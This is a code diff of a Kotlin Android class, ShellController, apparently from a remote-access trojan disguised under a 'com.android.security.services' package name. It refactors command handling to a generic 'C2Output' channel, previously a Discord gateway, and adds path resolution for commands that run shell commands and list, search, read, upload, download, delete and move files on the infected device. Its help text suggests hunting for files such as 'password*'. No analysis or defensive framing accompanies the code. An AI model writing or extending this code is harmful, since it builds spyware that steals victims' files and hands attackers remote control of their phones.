@@ -1,14 +1,14 @@
 package com.android.security.services.service.controllers
 
 import android.content.Context
-import com.android.security.services.system.DiscordGatewayClient
+import com.android.security.services.transport.C2Output
 import java.io.File
 
 class ShellController(private val ctx: Context) {
 
     var shellWorkingDir: String = "/sdcard"
 
-    suspend fun handleCommand(action: String, payload: String?, d: DiscordGatewayClient): Boolean {
+    suspend fun handleCommand(action: String, payload: String?, d: C2Output): Boolean {
         when (action) {
             "shell" -> { handleShell(payload, d); return true }
             "cd" -> { handleCd(payload, d); return true }
@@ -52,7 +52,7 @@ class ShellController(private val ctx: Context) {
         }
     } ?: "⚠️ Command timed out after 15s"
 
-    private suspend fun handleShell(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleShell(payload: String?, d: C2Output): String? {
         val cmd = payload ?: run {
             d.sendMsg(":terminal: **!shell**\nExecute shell command.\nUsage: `!shell <command>`\nCurrent dir: `$shellWorkingDir`")
             return null
@@ -109,7 +109,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleCd(target: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleCd(target: String?, d: C2Output): String? {
         val baseDir = File(shellWorkingDir)
         val newDir = when {
             target.isNullOrBlank() || target == "~" -> File("/sdcard")
@@ -135,7 +135,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handlePwd(d: DiscordGatewayClient): String? {
+    private suspend fun handlePwd(d: C2Output): String? {
         val embed = com.android.security.services.system.DiscordEmbed(
             title = "📁 Working Directory",
             color = 0x3498DB,
@@ -149,7 +149,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleDir(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleDir(payload: String?, d: C2Output): String? {
         val path = payload?.trim()?.ifBlank { null } ?: shellWorkingDir
         val resolved = shell("readlink -f \"$path\" 2>/dev/null || realpath \"$path\" 2>/dev/null || echo \"$path\"").trim()
         val raw = shell("ls -la \"$resolved/\" 2>/dev/null | head -60")
@@ -205,7 +205,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleTree(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleTree(payload: String?, d: C2Output): String? {
         val path = payload?.trim()?.ifBlank { null } ?: shellWorkingDir
         val result = shell("find -L \"$path\" -type f 2>/dev/null | head -100")
         if (result.isBlank()) {
@@ -232,7 +232,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleFind(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleFind(payload: String?, d: C2Output): String? {
         val name = payload?.trim()?.ifBlank { null }
         if (name == null) {
             d.sendMsg(":mag: **!find**\nSearch files by name.\nUsage: `!find <pattern>`\nExamples: `!find *.pdf`, `!find password*`")
@@ -264,13 +264,13 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleCat(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleCat(payload: String?, d: C2Output): String? {
         val path = payload?.trim()?.ifBlank { null }
         if (path == null) {
             d.sendMsg(":book: **!cat**\nRead file contents.\nUsage: `!cat <file_path>`")
             return null
         }
-        val f = File(path)
+        val f = resolveFilePath(path)
         if (!f.exists()) {
             d.sendMsg(":x: File not found: `$path`")
             return null
@@ -299,9 +299,9 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleStat(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleStat(payload: String?, d: C2Output): String? {
         val path = payload?.trim()?.ifBlank { null } ?: shellWorkingDir
-        val f = File(path)
+        val f = resolveFilePath(path)
         if (!f.exists()) {
             d.sendMsg(":x: Not found: `$path`")
             return null
@@ -342,7 +342,7 @@ class ShellController(private val ctx: Context) {
         return "█".repeat(pct) + "░".repeat(10 - pct) + " ${used * 100 / if (total > 0) total else 1}%"
     }
 
-    private suspend fun handleDisk(d: DiscordGatewayClient): String? {
+    private suspend fun handleDisk(d: C2Output): String? {
         val result = shell("df -h /data /sdcard /system 2>/dev/null || df /data /sdcard 2>/dev/null")
         if (result.isNotBlank() && !result.startsWith("Error:")) {
             val listing = "```\n${result.take(1900)}\n```"
@@ -376,7 +376,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleRecent(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleRecent(payload: String?, d: C2Output): String? {
         val count = payload?.trim()?.toIntOrNull()?.coerceIn(1, 50) ?: 20
         val result = shell("find /sdcard -type f -size +1c 2>/dev/null | head -500 | xargs ls -lt 2>/dev/null | head -$count")
         if (result.isNotBlank() && !result.startsWith("Error:")) {
@@ -403,7 +403,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleExt(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleExt(payload: String?, d: C2Output): String? {
         val ext = payload?.trim()?.lowercase()?.removePrefix(".")?.ifBlank { null }
         if (ext == null) {
             d.sendMsg(":file_folder: **!ext**\nFind files by extension.\nUsage: `!ext <extension>`\nExamples: `!ext pdf`, `!ext db`, `!ext jpg`")
@@ -434,13 +434,23 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleDownload(payload: String?, d: DiscordGatewayClient): String? {
+    private fun resolveFilePath(path: String): File {
+        val f = File(path)
+        if (f.exists()) return f
+        val rel = File(shellWorkingDir, path)
+        if (rel.exists()) return rel
+        val sdcard = File("/sdcard", path.trimStart('/'))
+        if (sdcard.exists()) return sdcard
+        return f
+    }
+
+    private suspend fun handleDownload(payload: String?, d: C2Output): String? {
         val filePath = payload?.trim()?.ifBlank { null }
         if (filePath == null) {
             d.sendMsg(":arrow_down: **!download**\nDownload a file from the device.\nUsage: `!download <file_path>`\nMax 25MB.")
             return null
         }
-        val file = File(filePath)
+        val file = resolveFilePath(filePath)
         var bytes: ByteArray? = null
         if (file.exists() && file.canRead()) {
             if (file.length() > 25 * 1024 * 1024) {
@@ -471,13 +481,13 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleUpload(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleUpload(payload: String?, d: C2Output): String? {
         val filePath = payload?.trim()
         if (filePath == null || filePath.isBlank()) {
             d.sendMsg(":book: **!upload**\nSend a file from the device.\nUsage: `!upload <file_path>`")
             return null
         }
-        val file = File(filePath)
+        val file = resolveFilePath(filePath)
         if (!file.exists()) {
             d.sendMsg(":x: **File not found**: `$filePath`")
             return null
@@ -491,13 +501,13 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleDelete(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleDelete(payload: String?, d: C2Output): String? {
         val path = payload?.trim()?.ifBlank { null }
         if (path == null) {
             d.sendMsg(":wastebasket: **!rm**\nDelete a file.\nUsage: `!rm <file_path>`")
             return null
         }
-        val f = File(path)
+        val f = resolveFilePath(path)
         if (!f.exists()) {
             d.sendMsg(":x: Not found: `$path`")
             return null
@@ -515,7 +525,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleMove(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleMove(payload: String?, d: C2Output): String? {
         val parts = payload?.trim()?.split("\\s+".toRegex())?.filter { it.isNotBlank() } ?: emptyList()
         if (parts.size < 2) {
             d.sendMsg(":truck: **!mv**\nMove/rename a file.\nUsage: `!mv <source> <destination>`")
@@ -528,7 +538,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleCopy(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleCopy(payload: String?, d: C2Output): String? {
         val parts = payload?.trim()?.split("\\s+".toRegex())?.filter { it.isNotBlank() } ?: emptyList()
         if (parts.size < 2) {
             d.sendMsg(":clipboard: **!cp**\nCopy a file.\nUsage: `!cp <source> <destination>`")
@@ -541,7 +551,7 @@ class ShellController(private val ctx: Context) {
         return null
     }
 
-    private suspend fun handleMkdir(payload: String?, d: DiscordGatewayClient): String? {
+    private suspend fun handleMkdir(payload: String?, d: C2Output): String? {
         val path = payload?.trim()?.ifBlank { null }
         if (path == null) {
             d.sendMsg(":file_folder: **!mkdir**\nCreate directory.\nUsage: `!mkdir <path>`")
